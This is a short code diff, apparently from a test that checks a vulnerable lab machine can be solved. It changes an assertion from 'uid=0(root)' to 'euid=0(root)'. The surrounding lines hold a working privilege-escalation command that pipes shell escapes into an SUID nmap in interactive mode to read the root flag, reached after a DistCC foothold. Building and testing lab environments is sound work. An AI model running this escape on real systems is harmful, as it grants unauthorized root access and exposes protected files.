@@ -70,7 +70,7 @@ def check_distcc(flags: dict[str, str]) -> None:
     root_output = distcc_exec(
         'printf "\\041id\\n\\041cat /root/root.txt\\nq\\n" | /usr/local/nmap/bin/nmap --interactive'
     )
-    assert "uid=0(root)" in root_output, f"Nmap SUID interactive escape did not become root: {root_output!r}"
+    assert "euid=0(root)" in root_output, f"Nmap SUID interactive escape did not retain effective root: {root_output!r}"
     assert flags["root"] in root_output, f"Nmap SUID path did not retrieve Root Flag: {root_output!r}"
     print("[PASS] DistCC daemon foothold -> Nmap 4.53 SUID interactive root; User and Root Flags retrieved")
 
